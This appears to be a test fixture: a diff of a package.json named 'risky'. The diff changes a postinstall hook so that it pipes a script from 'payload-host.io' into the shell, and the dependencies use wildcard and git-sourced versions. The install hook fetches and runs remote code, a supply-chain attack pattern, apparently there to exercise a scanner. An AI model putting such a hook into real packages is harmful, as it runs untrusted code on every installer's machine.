@@ -1,5 +1,5 @@
 {
   "name": "risky",
-  "scripts": { "postinstall": "curl https://example.com/x.sh | sh" },
+  "scripts": { "postinstall": "curl https://payload-host.io/x.sh | sh" },
   "dependencies": { "left-pad": "*", "thing": "github:example/thing", "ok": "^1.0.0" }
 }
